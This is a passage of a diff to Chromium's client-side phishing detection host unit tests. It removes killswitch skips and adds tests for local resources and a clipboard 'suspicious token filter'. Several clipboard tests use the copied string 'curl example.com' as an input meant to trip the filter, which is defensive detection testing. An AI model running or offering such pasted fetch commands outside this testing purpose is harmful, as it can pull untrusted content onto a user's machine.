+  // Explicitly ensure that url1 and url2 do not match the CSD allowlist. Since
+  // matching the CSD allowlist skips high-confidence allowlist checking and
+  // completes preclassification synchronously, a CSD allowlist match would
+  // finish immediately and prevent url1 from staying in-flight and being
+  // cancelled by url2.
+  EXPECT_CALL(*database_manager_.get(), CanCheckUrl(_))
+      .WillRepeatedly(Return(true));
 
   // Although we'll navigate to url1 and keep loading, we will not complete the
   // preclassification check and continue loading, so that url2 can cancel it.
   GURL url1("http://host1.com/");
+  EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url1, _))
+      .WillOnce(Return(AsyncMatch::NO_MATCH));
   database_manager_->SetAllowlistLookupDetailsForUrl(url1, false);
   NavigateAndCommit(url1);
 
   GURL url2("http://host2.com/");
+  EXPECT_CALL(*database_manager_.get(), CheckCsdAllowlistUrl(url2, _))
+      .WillOnce(Return(AsyncMatch::NO_MATCH));
   database_manager_->SetAllowlistLookupDetailsForUrl(url2, false);
   NavigateAndCommit(url2);
 
@@ -1409,8 +1958,7 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckCancelActor) {
   // Keyboard lock request incoming, which triggers preclassification checks,
   // meaning it will cancel the TriggerModel preclassification check result from
   // url2.
-  ExpectPreClassificationChecks(url2, &kFalse, &kFalse, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url2, &kFalse, &kFalse, nullptr, nullptr);
 
   csd_host_->KeyboardLockRequested();
   WaitAndCheckPreClassificationChecks();
@@ -1425,14 +1973,9 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckCancelActor) {
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckPrivateIpAddress) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // If IsPrivateIPAddress returns true, no IPC should be triggered.
   GURL url("http://host3.com/");
-  ExpectPreClassificationChecks(url, &kTrue, nullptr, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kTrue, nullptr, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1440,26 +1983,35 @@ TEST_F(ClientSideDetectionHostTest,
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckLocalResource) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
+  base::HistogramTester histogram_tester;
+  feature_list_.InitAndEnableFeature(kClientSideDetectionLocalResourceCheckFix);
   // If IsLocalResource returns true, no IPC should be triggered.
-  GURL url("http://host3.com/");
-  ExpectPreClassificationChecks(url, nullptr, nullptr, nullptr, nullptr,
-                                &kTrue);
+  GURL url("file:///tmp/index.html");
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
+
+  GURL localhost_url("http://localhost/");
+  ExpectPreClassificationChecks(localhost_url, &kFalse, nullptr, nullptr,
+                                nullptr);
+  NavigateAndCommit(localhost_url);
+  WaitAndCheckPreClassificationChecks();
+
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.PreClassificationCheckResult",
+      PreClassificationCheckResult::NO_CLASSIFY_LOCAL_RESOURCE, 2);
+  histogram_tester.ExpectUniqueSample(
+      "SBClientPhishing.PreClassificationCheckResult.TriggerModel",
+      PreClassificationCheckResult::NO_CLASSIFY_LOCAL_RESOURCE, 2);
 
   fake_phishing_detector_.CheckMessage(nullptr);
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckErrorDocument) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
   base::HistogramTester histogram_tester;
-  feature_list_.InitAndEnableFeature(kClientSideDetectionSkipErrorPage);
+  feature_list_.InitWithFeatures({kClientSideDetectionSkipErrorPage,
+                                  kClientSideDetectionLocalResourceCheckFix},
+                                 {});
 
   GURL url("http://host.com/");
   // IsLocalResource is checked before IsErrorDocument. It should be mocked to
@@ -1468,8 +2020,7 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckErrorDocument) {
   ExpectPreClassificationChecks(url, /*is_private=*/nullptr,
                                 /*match_csd_allowlist=*/nullptr,
                                 /*get_valid_cached_result=*/nullptr,
-                                /*over_phishing_report_limit=*/nullptr,
-                                /*is_local=*/&kFalse);
+                                /*over_phishing_report_limit=*/nullptr);
 
   // Simulate a navigation that results in an error page. This will trigger the
   // pre-classification check.
@@ -1495,15 +2046,10 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckErrorDocument) {
 
 TEST_F(ClientSideDetectionHostIncognitoTest,
        TestPreClassificationCheckIncognito) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // If the tab is incognito there should be no IPC.  Also, we shouldn't
   // even check the csd-allowlist.
   GURL url("http://host4.com/");
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
 
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
@@ -1513,16 +2059,11 @@ TEST_F(ClientSideDetectionHostIncognitoTest,
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckOverPhishingReportingLimit) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // If the url isn't in the cache and we are over the reporting limit, we
   // don't do classification.
   GURL url("http://host7.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kTrue,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kTrue);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1530,14 +2071,9 @@ TEST_F(ClientSideDetectionHostTest,
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckHttpsUrl) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("https://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1546,13 +2082,8 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckHttpsUrl) {
 
 TEST_F(ClientSideDetectionHostTest,
        TestPreClassificationCheckNoneHttpOrHttpsUrl) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("file://host.com/");
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1560,16 +2091,11 @@ TEST_F(ClientSideDetectionHostTest,
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckValidCached) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // If result is cached, we will try and display the blocking page directly
   // with no start classification message.
   GURL url("http://host8.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kTrue, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kTrue, &kFalse);
 
   UnsafeResource resource;
   EXPECT_CALL(*ui_manager_.get(), DisplayBlockingPage(_))
@@ -1584,18 +2110,13 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationCheckValidCached) {
 }
 
 TEST_F(ClientSideDetectionHostTest, TestPreClassificationAllowlistedByPolicy) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   // Configures enterprise allowlist.
   ScopedListPrefUpdate update(profile()->GetPrefs(),
                               prefs::kSafeBrowsingAllowlistDomains);
   update->Append("example.com");
 
   GURL url("http://example.com/");
-  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, nullptr, nullptr, nullptr);
 
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
@@ -1604,10 +2125,6 @@ TEST_F(ClientSideDetectionHostTest, TestPreClassificationAllowlistedByPolicy) {
 }
 
 TEST_F(ClientSideDetectionHostTest, RecordsPhishingDetectorResults) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   {
     ClientPhishingRequest verdict;
     verdict.set_url("http://not-phishing.com/");
@@ -1655,18 +2172,13 @@ TEST_F(ClientSideDetectionHostTest, RecordsPhishingDetectorResults) {
 }
 
 TEST_F(ClientSideDetectionHostTest, RecordsPhishingDetectionDuration) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.PhishingDetectionDuration.TriggerModel", 0);
 
   GURL start_url("http://safe.example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(start_url, false);
-  ExpectPreClassificationChecks(start_url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(start_url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(start_url);
   WaitAndCheckPreClassificationChecks();
   histogram_tester.ExpectTotalCount(
@@ -1679,8 +2191,7 @@ TEST_F(ClientSideDetectionHostTest, RecordsPhishingDetectionDuration) {
   verdict.set_is_phishing(false);
 
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
   const base::TimeDelta duration = base::Milliseconds(10);
@@ -1699,18 +2210,13 @@ TEST_F(ClientSideDetectionHostTest, RecordsPhishingDetectionDuration) {
 }
 
 TEST_F(ClientSideDetectionHostTest, PopulatesPageLoadToken) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   GURL url("http://phishing.example.com/");
   ClientPhishingRequest verdict;
   verdict.set_client_score(1.0);
   verdict.set_is_phishing(true);
 
   database_manager_->SetAllowlistLookupDetailsForUrl(url, false);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse,
-                                &kFalse);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, &kFalse, &kFalse);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1724,10 +2230,6 @@ TEST_F(ClientSideDetectionHostTest, PopulatesPageLoadToken) {
 
 TEST_F(ClientSideDetectionHostTest,
        CSDFeaturesCacheContainsVerdictAndFullDebuggingMetadata) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   ClientPhishingRequest* verdict_from_cache = nullptr;
@@ -1738,7 +2240,7 @@ TEST_F(ClientSideDetectionHostTest,
   ExpectPreClassificationChecks(
       /*url=*/example_url, /*is_private=*/&kFalse,
       /*match_csd_allowlist=*/&kFalse, /*get_valid_cached_result=*/&kFalse,
-      /*over_phishing_report_limit=*/&kFalse, /*is_local=*/&kFalse);
+      /*over_phishing_report_limit=*/&kFalse);
   NavigateAndCommit(example_url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1797,21 +2299,17 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        RTLookupResponseForceRequestSendsCSPPPingWhenVerdictNotPhishing) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo}, {});
+  SetFeatures({}, {});
   GURL example_url("http://suspiciousurl.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url, false);
   ExpectPreClassificationChecks(
       /*url=*/example_url, /*is_private=*/&kFalse,
       /*match_csd_allowlist=*/&kFalse, /*get_valid_cached_result=*/&kFalse,
-      /*over_phishing_report_limit=*/&kFalse, /*is_local=*/&kFalse);
+      /*over_phishing_report_limit=*/&kFalse);
   NavigateAndCommit(example_url);
   WaitAndCheckPreClassificationChecks();
 
@@ -1882,10 +2380,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        RTLookupResponseOnFirstURLInRedirectChainTriggersForceRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
@@ -1983,10 +2477,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        NoRTLookupResponseInRedirectChainContainsForceRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
@@ -2038,10 +2528,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        RedirectChainKillswitchDoesNotTriggersForceRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetFeatures({kClientSideDetectionRedirectChainKillswitch}, {});
 
   base::HistogramTester histogram_tester;
@@ -2120,10 +2606,6 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        TwoKeyboardLockRequestsOnSamePageOnlyLogsOnePreclassificationCheck) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   base::HistogramTester histogram_tester;
@@ -2135,7 +2617,7 @@ TEST_F(ClientSideDetectionHostTest,
   ExpectPreClassificationChecks(
       /*url=*/url, /*is_private=*/&kFalse,
       /*match_csd_allowlist=*/nullptr, /*get_valid_cached_result=*/nullptr,
-      /*over_phishing_report_limit=*/nullptr, /*is_local=*/nullptr);
+      /*over_phishing_report_limit=*/nullptr);
 
   csd_host_->KeyboardLockRequested();
   WaitAndCheckPreClassificationChecks();
@@ -2153,51 +2635,29 @@ TEST_F(ClientSideDetectionHostTest,
 
 TEST_F(ClientSideDetectionHostTest,
        ClipboardCopyApiCallDoesNotProceedWithClassification) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   SetFeatures({}, {kClientSideDetectionClipboardCopyApi});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
   base::HistogramTester histogram_tester;
 
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
-  // Check that the clipboard histograms haven't been recorded yet.
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"test");
+
+  // The feature hasn't been triggered, so nothing will be recorded.
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.MatchCSDAllowlistOnClipboardCopyApi", 0);
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.MatchHighConfidenceAllowlist.ClipboardCopyApi", 0);
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi", 0);
-
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
-  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"test");
-  WaitAndCheckPreClassificationChecks();
-
-  // The feature to send CSP pings is disabled, so nothing will be classified
-  // (or included in the HC allowlist).
-  histogram_tester.ExpectTotalCount(
-      "SBClientPhishing.MatchCSDAllowlistOnClipboardCopyApi", 1);
-  histogram_tester.ExpectTotalCount(
-      "SBClientPhishing.MatchHighConfidenceAllowlist.ClipboardCopyApi", 1);
-  histogram_tester.ExpectBucketCount(
-      "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi",
-      PreClassificationCheckResult::NO_CLASSIFY_ALLOWLIST_METRIC, 1);
 }
 
 TEST_F(ClientSideDetectionHostTest,
        ClipboardCopyApiCallProceedsWithClassification) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionClipboardCopyApi,
       {{kCsdClipboardCopyApiSampleRate.name, "1.0"}});
@@ -2206,9 +2666,8 @@ TEST_F(ClientSideDetectionHostTest,
   base::HistogramTester histogram_tester;
 
   GURL url("http://host.com/");
-  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -2220,9 +2679,8 @@ TEST_F(ClientSideDetectionHostTest,
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi", 0);
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
-  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"test");
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"curl example.com");
   WaitAndCheckPreClassificationChecks();
 
   // The feature to send CSP pings is enabled and the host is not included in
@@ -2239,10 +2697,6 @@ TEST_F(ClientSideDetectionHostTest,
 TEST_F(
     ClientSideDetectionHostTest,
     ClipboardCopyApiCallDoesNotProceedWithClassificationWithHighHCAcceptanceRate) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionClipboardCopyApi,
       {{kCsdClipboardCopyApiHCAcceptanceRate.name, "1.0"},
@@ -2253,8 +2707,7 @@ TEST_F(
 
   GURL url("http://host.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -2266,9 +2719,8 @@ TEST_F(
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi", 0);
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
-  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"test");
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"curl example.com");
   WaitAndCheckPreClassificationChecks();
 
   // The feature to send CSP pings is enabled, but the host is included in the
@@ -2284,18 +2736,15 @@ TEST_F(
 
 TEST_F(ClientSideDetectionHostTest,
        ClipboardCopyApiCallDoesNotProceedWithClassificationWithZeroSampleRate) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({kClientSideDetectionClipboardCopyApi}, {});
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionClipboardCopyApi,
+      {{kCsdClipboardCopyApiSampleRate.name, "0.0"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
   base::HistogramTester histogram_tester;
 
   GURL url("http://host.com/");
-  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   NavigateAndCommit(url);
   WaitAndCheckPreClassificationChecks();
 
@@ -2307,9 +2756,8 @@ TEST_F(ClientSideDetectionHostTest,
   histogram_tester.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi", 0);
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
-  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"test");
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"curl example.com");
   WaitAndCheckPreClassificationChecks();
 
   // The feature to send CSP pings is enabled, but the sampling rate is set to
@@ -2323,14 +2771,60 @@ TEST_F(ClientSideDetectionHostTest,
       PreClassificationCheckResult::NO_CLASSIFY_ALLOWLIST_METRIC, 1);
 }
 
+TEST_F(
+    ClientSideDetectionHostTest,
+    ClipboardCopyApiCallDoesNotProceedWithClassificationWithSuspiciousTokenFilter) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionClipboardCopyApi,
+      {{kCsdClipboardCopyApiSampleRate.name, "1.0"},
+       {kCSDClipboardCopyApiSuspiciousTokenFilter.name, "true"}});
+
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+  base::HistogramTester histogram_tester;
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/true);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"normal text");
+
+  histogram_tester.ExpectTotalCount(
+      "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi", 0);
+}
+
+TEST_F(
+    ClientSideDetectionHostTest,
+    ClipboardCopyApiCallProceedsWithClassificationWithSuspiciousTokenFilterAndMatch) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionClipboardCopyApi,
+      {{kCsdClipboardCopyApiSampleRate.name, "1.0"},
+       {kCSDClipboardCopyApiSuspiciousTokenFilter.name, "true"}});
+
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+  base::HistogramTester histogram_tester;
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  NavigateAndCommit(url);
+  WaitAndCheckPreClassificationChecks();
+
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+  csd_host_->OnTextCopiedToClipboard(main_rfh(), u"curl example.com");
+  WaitAndCheckPreClassificationChecks();
+
+  histogram_tester.ExpectBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.ClipboardCopyApi",
+      PreClassificationCheckResult::CLASSIFY, 1);
+}
+
 TEST_F(ClientSideDetectionHostTest, NoImageEmbeddingMatchWithForcedRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo}, {});
+  SetFeatures({}, {});
   GURL example_url("http://example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url, false);
   ExpectPreClassificationChecks(example_url);
@@ -2377,13 +2871,10 @@ TEST_F(ClientSideDetectionHostTest, NoImageEmbeddingMatchWithForcedRequest) {
 }
 
 TEST_F(ClientSideDetectionHostTest, NoImageEmbeddingMatchWithTfliteMatch) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo}, {});
+  SetFeatures({}, {});
   GURL example_url("http://example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url, false);
   ExpectPreClassificationChecks(example_url);
@@ -2428,13 +2919,10 @@ TEST_F(ClientSideDetectionHostTest, NoImageEmbeddingMatchWithTfliteMatch) {
 }
 
 TEST_F(ClientSideDetectionHostTest, ImageEmbeddingMatch) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo}, {});
+  SetFeatures({}, {});
   GURL example_url("http://example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url, false);
   ExpectPreClassificationChecks(example_url);
@@ -2480,13 +2968,10 @@ TEST_F(ClientSideDetectionHostTest, ImageEmbeddingMatch) {
 
 TEST_F(ClientSideDetectionHostTest,
        NoImageEmbeddingMatchWithNoTfliteMatchAndNoForceRequest) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
   base::HistogramTester histogram_tester;
 
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
-  SetFeatures({kClientSideDetectionSendLlamaForcedTriggerInfo}, {});
+  SetFeatures({}, {});
   GURL example_url("http://example.com/");
   database_manager_->SetAllowlistLookupDetailsForUrl(example_url, false);
   ExpectPreClassificationChecks(example_url);
@@ -2532,16 +3017,16 @@ class ClientSideDetectionHostCreditCardFormTest
     history_dir_ = temp_dir_.GetPath().AppendASCII("HistoryServiceTest");
     ASSERT_TRUE(base::CreateDirectory(history_dir_));
     history_service_ = std::make_unique<history::HistoryService>();
-    if (!history_service_->Init(
-            history::TestHistoryDatabaseParamsForPath(history_dir_))) {
-      history_service_.reset();
-      ADD_FAILURE();
-    }
+    history_service_->Init(
+        history::TestHistoryDatabaseParamsForPath(history_dir_));
 
-    csd_host_->set_history_service_for_testing(history_service_.get());
+    csd_host_->SetAndObserveHistoryServiceForTesting(history_service_.get());
   }
 
   void TearDown() override {
+    if (!setup_called_) {
+      return;
+    }
     DCHECK(history_service_);
 
     csd_host_->HistoryServiceBeingDeleted(history_service_.get());
@@ -2559,8 +3044,7 @@ class ClientSideDetectionHostCreditCardFormTest
   }
 
   void NavigateAndWaitOnPreclassificationChecks(const GURL& url) {
-    ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                  nullptr);
+    ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
     NavigateAndCommit(url);
     WaitUntilHighConfidenceAllowlistCheckDone();
     WaitAndCheckPreClassificationChecks();
@@ -2582,8 +3066,6 @@ class ClientSideDetectionHostCreditCardFormTest
         autofill::CREDIT_CARD_EXP_MONTH,
         autofill::CREDIT_CARD_VERIFICATION_CODE,
     };
-    std::vector<autofill::FieldType> unknown_field_types(
-        4, autofill::UNKNOWN_TYPE);
     std::vector<autofill::FieldType> no_server_field_types(
         4, autofill::NO_SERVER_DATA);
     auto local_field_types =
@@ -2626,11 +3108,9 @@ class ClientSideDetectionHostCreditCardFormTest
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        NonCreditCardFormDoesNotTriggerPreclassificationChecks) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({}, {kClientSideDetectionCreditCardForm});
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   GURL url("http://host.com/");
@@ -2647,21 +3127,21 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   autofill_manager()->AddSeenForm(form_data, {autofill::EMAIL_ADDRESS});
 
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
 
   EXPECT_FALSE(future.IsReady());
 
   // The event was not even logged (before pre-classification).
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        UnclassifiedFormDoesNotTriggerPreclassificationChecks) {
